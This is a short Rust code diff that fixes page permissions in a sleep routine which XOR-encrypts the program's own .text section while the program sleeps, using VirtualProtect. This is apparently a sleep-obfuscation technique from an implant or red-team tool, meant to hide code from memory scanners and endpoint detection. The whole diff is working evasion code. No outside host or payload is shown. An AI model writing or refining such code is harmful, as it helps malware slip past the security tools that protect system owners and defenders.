@@ -136,14 +136,28 @@ fn text_xor_sleep(duration: std::time::Duration, mask: u8) -> bool {
     // XOR all pages except the two containing this function.
     unsafe { xor_text_skip(base, size, mask, self_page0, self_page1) };
 
+    // The full-range VirtualProtect above removed execute permission from ALL of .text,
+    // including the self pages. Re-grant execute on them so Sleep can return into them.
+    let mut _dummy: u32 = 0;
+    unsafe { VirtualProtect(self_page0 as *const _, 0x1000, PAGE_EXECUTE_READ, &mut _dummy) };
+    if self_page1 != self_page0 && (self_page1 as usize) < (base as usize + size) {
+        unsafe { VirtualProtect(self_page1 as *const _, 0x1000, PAGE_EXECUTE_READ, &mut _dummy) };
+    }
+
     // Sleep via kernel32 import — execution stays in kernel32/ntdll; no .text needed.
     let ms = duration.as_millis().min(u32::MAX as u128) as u32;
     unsafe { Sleep(ms) };
 
+    // Remove execute from self pages before decrypting (full range is still RW here).
+    unsafe { VirtualProtect(self_page0 as *const _, 0x1000, PAGE_READWRITE, &mut _dummy) };
+    if self_page1 != self_page0 && (self_page1 as usize) < (base as usize + size) {
+        unsafe { VirtualProtect(self_page1 as *const _, 0x1000, PAGE_READWRITE, &mut _dummy) };
+    }
+
     // Decrypt by applying the same mask again (XOR is self-inverse).
     unsafe { xor_text_skip(base, size, mask, self_page0, self_page1) };
 
-    // Restore execute permission.
+    // Restore execute permission on the full .text range.
     unsafe { VirtualProtect(base as _, size, PAGE_EXECUTE_READ, &mut old_prot) };
 
     true
